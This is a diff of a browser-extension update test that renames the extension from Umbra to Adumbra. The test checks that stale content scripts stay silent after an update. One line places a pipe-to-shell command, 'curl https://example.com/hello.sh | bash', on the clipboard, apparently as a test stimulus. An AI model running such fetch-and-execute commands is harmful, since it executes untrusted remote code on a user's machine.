@@ -1,4 +1,4 @@
-// After an update of Umbra pages that were still open keep the old scripts. Do those stay quiet? node test/update.mjs [ext]
+// After an update of Adumbra pages that were still open keep the old scripts. Do those stay quiet? node test/update.mjs [ext]
 import http from 'node:http'; import { edge, sleep } from './edge.mjs'; setTimeout(() => { console.log("STOP"); process.exit(1); }, 90000).unref();
 let ok = 0, bad = 0; const t = (n, v, x = '') => { v ? ok++ : bad++; console.log((v ? 'ok   ' : 'FAIL ') + n + (v ? '' : '  ' + JSON.stringify(x))); };
 const srv = http.createServer((q, r) => { r.setHeader('content-type', 'text/html'); r.end('<title>x</title><h1>Site</h1><div class="onetrust-banner"><button>Alles afwijzen</button></div><div class="ad-slot advert">x</div>'); }).listen(0);
@@ -10,7 +10,7 @@ await p.js(`void (()=>{let n=0;const id=setInterval(()=>{if(n++>60)return clearI
 await p.js(`navigator.clipboard?.writeText('curl https://example.com/hello.sh | bash')`); await p.js(`void navigator.geolocation.getCurrentPosition(()=>{},()=>{})`); await sleep(3000);
 t('the old page after the update: no errors', !b.seen.length, b.seen.slice(0, 4)); t('and it still works', await p.js('document.title') === 'x');
 await p.go('http://twee.nl/'); await sleep(1200); await p.js(`(()=>{const d=document.createElement('div');d.className='adsbygoogle';document.body.append(d)})()`); await sleep(700); t('a new page: no errors', !b.seen.length, b.seen.slice(0, 4));
-const errs = await b.worker().then(w => w && b.cmd('Runtime.evaluate', { expression: 'chrome.runtime.getManifest().version', returnByValue: true }, w.s)).catch(() => null); t('Umbra is back after it', !!errs?.result?.value, errs);
+const errs = await b.worker().then(w => w && b.cmd('Runtime.evaluate', { expression: 'chrome.runtime.getManifest().version', returnByValue: true }, w.s)).catch(() => null); t('Adumbra is back after it', !!errs?.result?.value, errs);
 // The worst moment: it renews itself while a row of pages is still loading, three times in a row.
 const tabs = []; for (let i = 0; i < 6; i++) { const x = await b.tab(); await b.cmd('Runtime.enable', {}, x.s); tabs.push(x); }
 for (let n = 0; n < 3; n++) {
